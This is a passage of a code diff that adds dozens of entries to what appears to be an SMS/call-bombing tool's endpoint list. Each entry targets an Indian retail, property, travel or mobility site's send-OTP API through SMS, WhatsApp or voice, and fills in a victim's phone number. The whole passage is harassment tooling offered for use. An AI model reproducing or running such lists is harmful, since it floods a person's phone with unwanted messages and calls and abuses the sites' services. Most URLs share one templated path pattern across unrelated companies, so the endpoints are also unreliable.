+    {'name': 'MaxFashion SMS', 'kind': 'sms', 'url': 'https://www.maxfashion.in/in/en/login/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'MaxFashion WhatsApp', 'kind': 'wa', 'url': 'https://www.maxfashion.in/in/en/login/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'MaxFashion Call', 'kind': 'call', 'url': 'https://www.maxfashion.in/in/en/login/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Pantaloons SMS', 'kind': 'sms', 'url': 'https://www.pantaloons.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Pantaloons WhatsApp', 'kind': 'wa', 'url': 'https://www.pantaloons.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Pantaloons Call', 'kind': 'call', 'url': 'https://www.pantaloons.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'FabIndia SMS', 'kind': 'sms', 'url': 'https://www.fabindia.com/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'FabIndia WhatsApp', 'kind': 'wa', 'url': 'https://www.fabindia.com/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'FabIndia Call', 'kind': 'call', 'url': 'https://www.fabindia.com/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Biba SMS', 'kind': 'sms', 'url': 'https://www.biba.in/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Biba WhatsApp', 'kind': 'wa', 'url': 'https://www.biba.in/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Biba Call', 'kind': 'call', 'url': 'https://www.biba.in/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Manyavar SMS', 'kind': 'sms', 'url': 'https://www.manyavar.com/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Manyavar WhatsApp', 'kind': 'wa', 'url': 'https://www.manyavar.com/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Manyavar Call', 'kind': 'call', 'url': 'https://www.manyavar.com/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'WForWoman SMS', 'kind': 'sms', 'url': 'https://www.wforwoman.com/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'WForWoman WhatsApp', 'kind': 'wa', 'url': 'https://www.wforwoman.com/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'WForWoman Call', 'kind': 'call', 'url': 'https://www.wforwoman.com/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'BlueStone SMS', 'kind': 'sms', 'url': 'https://www.bluestone.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'BlueStone WhatsApp', 'kind': 'wa', 'url': 'https://www.bluestone.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'BlueStone Call', 'kind': 'call', 'url': 'https://www.bluestone.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'KalyanJewellers SMS', 'kind': 'sms', 'url': 'https://www.kalyanjewellers.net/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'KalyanJewellers WhatsApp', 'kind': 'wa', 'url': 'https://www.kalyanjewellers.net/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'KalyanJewellers Call', 'kind': 'call', 'url': 'https://www.kalyanjewellers.net/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'MalabarGold SMS', 'kind': 'sms', 'url': 'https://www.malabargoldanddiamonds.com/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'MalabarGold WhatsApp', 'kind': 'wa', 'url': 'https://www.malabargoldanddiamonds.com/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'MalabarGold Call', 'kind': 'call', 'url': 'https://www.malabargoldanddiamonds.com/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Tanishq SMS', 'kind': 'sms', 'url': 'https://www.tanishq.co.in/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Tanishq WhatsApp', 'kind': 'wa', 'url': 'https://www.tanishq.co.in/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Tanishq Call', 'kind': 'call', 'url': 'https://www.tanishq.co.in/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Pepperfry SMS', 'kind': 'sms', 'url': 'https://www.pepperfry.com/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Pepperfry WhatsApp', 'kind': 'wa', 'url': 'https://www.pepperfry.com/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Pepperfry Call', 'kind': 'call', 'url': 'https://www.pepperfry.com/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'HomeCentre SMS', 'kind': 'sms', 'url': 'https://www.homecentre.in/in/en/api/v1/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'HomeCentre WhatsApp', 'kind': 'wa', 'url': 'https://www.homecentre.in/in/en/api/v1/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'HomeCentre Call', 'kind': 'call', 'url': 'https://www.homecentre.in/in/en/api/v1/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Furlenco SMS', 'kind': 'sms', 'url': 'https://www.furlenco.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Furlenco WhatsApp', 'kind': 'wa', 'url': 'https://www.furlenco.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Furlenco Call', 'kind': 'call', 'url': 'https://www.furlenco.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'CityFurnish SMS', 'kind': 'sms', 'url': 'https://www.cityfurnish.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'CityFurnish WhatsApp', 'kind': 'wa', 'url': 'https://www.cityfurnish.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'CityFurnish Call', 'kind': 'call', 'url': 'https://www.cityfurnish.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Rentickle SMS', 'kind': 'sms', 'url': 'https://www.rentickle.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Rentickle WhatsApp', 'kind': 'wa', 'url': 'https://www.rentickle.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Rentickle Call', 'kind': 'call', 'url': 'https://www.rentickle.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Nestaway SMS', 'kind': 'sms', 'url': 'https://www.nestaway.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Nestaway WhatsApp', 'kind': 'wa', 'url': 'https://www.nestaway.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Nestaway Call', 'kind': 'call', 'url': 'https://www.nestaway.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'ZoloStays SMS', 'kind': 'sms', 'url': 'https://www.zolostays.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'ZoloStays WhatsApp', 'kind': 'wa', 'url': 'https://www.zolostays.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'ZoloStays Call', 'kind': 'call', 'url': 'https://www.zolostays.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'StanzaLiving SMS', 'kind': 'sms', 'url': 'https://www.stanzaliving.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'StanzaLiving WhatsApp', 'kind': 'wa', 'url': 'https://www.stanzaliving.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'StanzaLiving Call', 'kind': 'call', 'url': 'https://www.stanzaliving.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'SquareYards SMS', 'kind': 'sms', 'url': 'https://www.squareyards.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'SquareYards WhatsApp', 'kind': 'wa', 'url': 'https://www.squareyards.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'SquareYards Call', 'kind': 'call', 'url': 'https://www.squareyards.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': '99Acres SMS', 'kind': 'sms', 'url': 'https://www.99acres.com/api/v1/user/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': '99Acres WhatsApp', 'kind': 'wa', 'url': 'https://www.99acres.com/api/v1/user/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': '99Acres Call', 'kind': 'call', 'url': 'https://www.99acres.com/api/v1/user/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'PropTiger SMS', 'kind': 'sms', 'url': 'https://www.proptiger.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'PropTiger WhatsApp', 'kind': 'wa', 'url': 'https://www.proptiger.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'PropTiger Call', 'kind': 'call', 'url': 'https://www.proptiger.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Ixigo SMS', 'kind': 'sms', 'url': 'https://www.ixigo.com/api/v2/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Ixigo WhatsApp', 'kind': 'wa', 'url': 'https://www.ixigo.com/api/v2/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Ixigo Call', 'kind': 'call', 'url': 'https://www.ixigo.com/api/v2/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'ConfirmTkt SMS', 'kind': 'sms', 'url': 'https://securedapi.confirmtkt.com/api/v1/user/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'ConfirmTkt WhatsApp', 'kind': 'wa', 'url': 'https://securedapi.confirmtkt.com/api/v1/user/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'ConfirmTkt Call', 'kind': 'call', 'url': 'https://securedapi.confirmtkt.com/api/v1/user/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Trainman SMS', 'kind': 'sms', 'url': 'https://api.trainman.in/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Trainman WhatsApp', 'kind': 'wa', 'url': 'https://api.trainman.in/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Trainman Call', 'kind': 'call', 'url': 'https://api.trainman.in/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'RailYatri SMS', 'kind': 'sms', 'url': 'https://www.railyatri.in/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'RailYatri WhatsApp', 'kind': 'wa', 'url': 'https://www.railyatri.in/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'RailYatri Call', 'kind': 'call', 'url': 'https://www.railyatri.in/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'AbhiBus SMS', 'kind': 'sms', 'url': 'https://www.abhibus.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'AbhiBus WhatsApp', 'kind': 'wa', 'url': 'https://www.abhibus.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'AbhiBus Call', 'kind': 'call', 'url': 'https://www.abhibus.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'ZingBus SMS', 'kind': 'sms', 'url': 'https://www.zingbus.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'ZingBus WhatsApp', 'kind': 'wa', 'url': 'https://www.zingbus.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'ZingBus Call', 'kind': 'call', 'url': 'https://www.zingbus.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'IntrCity SMS', 'kind': 'sms', 'url': 'https://www.intrcity.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'IntrCity WhatsApp', 'kind': 'wa', 'url': 'https://www.intrcity.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'IntrCity Call', 'kind': 'call', 'url': 'https://www.intrcity.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Cleartrip SMS', 'kind': 'sms', 'url': 'https://www.cleartrip.com/api/v1/accounts/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Cleartrip WhatsApp', 'kind': 'wa', 'url': 'https://www.cleartrip.com/api/v1/accounts/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Cleartrip Call', 'kind': 'call', 'url': 'https://www.cleartrip.com/api/v1/accounts/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Yatra SMS', 'kind': 'sms', 'url': 'https://www.yatra.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Yatra WhatsApp', 'kind': 'wa', 'url': 'https://www.yatra.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Yatra Call', 'kind': 'call', 'url': 'https://www.yatra.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'AkbarTravels SMS', 'kind': 'sms', 'url': 'https://www.akbartravels.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'AkbarTravels WhatsApp', 'kind': 'wa', 'url': 'https://www.akbartravels.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'AkbarTravels Call', 'kind': 'call', 'url': 'https://www.akbartravels.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'HappyEasyGo SMS', 'kind': 'sms', 'url': 'https://www.happyeasygo.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'HappyEasyGo WhatsApp', 'kind': 'wa', 'url': 'https://www.happyeasygo.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'HappyEasyGo Call', 'kind': 'call', 'url': 'https://www.happyeasygo.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Travolook SMS', 'kind': 'sms', 'url': 'https://www.travolook.in/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Travolook WhatsApp', 'kind': 'wa', 'url': 'https://www.travolook.in/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Travolook Call', 'kind': 'call', 'url': 'https://www.travolook.in/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Zoomcar SMS', 'kind': 'sms', 'url': 'https://www.zoomcar.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Zoomcar WhatsApp', 'kind': 'wa', 'url': 'https://www.zoomcar.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Zoomcar Call', 'kind': 'call', 'url': 'https://www.zoomcar.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'NammaYatri SMS', 'kind': 'sms', 'url': 'https://api.nammayatri.in/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'NammaYatri WhatsApp', 'kind': 'wa', 'url': 'https://api.nammayatri.in/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'NammaYatri Call', 'kind': 'call', 'url': 'https://api.nammayatri.in/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Bounce SMS', 'kind': 'sms', 'url': 'https://api.bounceshare.com/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'SMS'}},
